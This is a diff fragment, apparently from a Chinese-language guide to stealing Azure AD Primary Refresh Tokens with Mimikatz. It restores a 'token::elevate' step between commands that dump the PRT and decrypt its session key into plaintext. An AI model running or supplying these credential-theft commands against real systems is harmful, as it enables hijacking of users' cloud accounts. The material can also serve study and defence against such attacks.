@@ -31,7 +31,7 @@ sekurlsa::cloudap
 # 记录 Prt 字段（base64 编码的 PRT）和 ProofOfPossessionKey 中的 KeyValue
 
 # 步骤 2：提升到 SYSTEM 解密 Session Key
-token:<REDACTED>
+token::elevate
 dpapi::cloudapkd /keyvalue:<EncryptedKeyBlob> /unprotect
 # 输出：Clear key（明文 Session Key）、Derived Key、Context
 
